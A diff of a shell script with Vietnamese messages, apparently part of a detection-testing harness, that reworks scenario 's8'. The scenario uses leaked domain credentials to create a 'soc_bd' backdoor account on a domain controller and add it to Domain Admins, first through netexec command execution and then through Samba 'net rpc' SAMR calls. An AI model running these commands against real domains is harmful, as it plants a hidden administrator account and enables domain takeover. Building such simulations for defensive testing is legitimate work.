@@ -57,10 +57,13 @@ case "$S" in
     else echo "  không có netexec/nxc"; exit 1; fi
     ;;
   s8)
-    : "${S8_USER:?cần S8_USER (user bị lộ)}" "${S8_PASS:?cần S8_PASS}" "${DOMAIN:=corp.internal}"
-    NX="$(command -v netexec || command -v nxc)"
-    NEWU="soc_backdoor$(date +%H%M)"
-    timeout 60 "$NX" smb "$DC" -u "$S8_USER" -p "$S8_PASS" -x "net user $NEWU P@ssw0rd!$RANDOM /add /domain && net group \"Domain Admins\" $NEWU /add /domain" 2>&1 | tail -5
+    : "${S8_USER:?cần S8_USER (user bị lộ)}" "${S8_PASS:?cần S8_PASS}" "${DOMAIN:=CORP}"
+    NEWU="soc_bd$(date +%H%M%S)"; NP="Bd$(date +%s)!x9"
+    # net rpc (Samba) — chỉ giao thức quản trị AD (SAMR), không thực thi lệnh trên DC
+    timeout 60 net rpc user add "$NEWU" "$NP" -U "$DOMAIN/$S8_USER%$S8_PASS" -S "$DC" 2>&1 | tail -2
+    timeout 60 net rpc group addmem "Domain Admins" "$NEWU" -U "$DOMAIN/$S8_USER%$S8_PASS" -S "$DC" 2>&1 | tail -2
+    echo "  Domain Admins: $(timeout 60 net rpc group members "Domain Admins" -U "$DOMAIN/$S8_USER%$S8_PASS" -S "$DC" 2>/dev/null | tr '
+' ' ')"
     echo "  user mới: $NEWU"
     ;;
   *) echo "kịch bản không hỗ trợ: $S"; exit 2 ;;
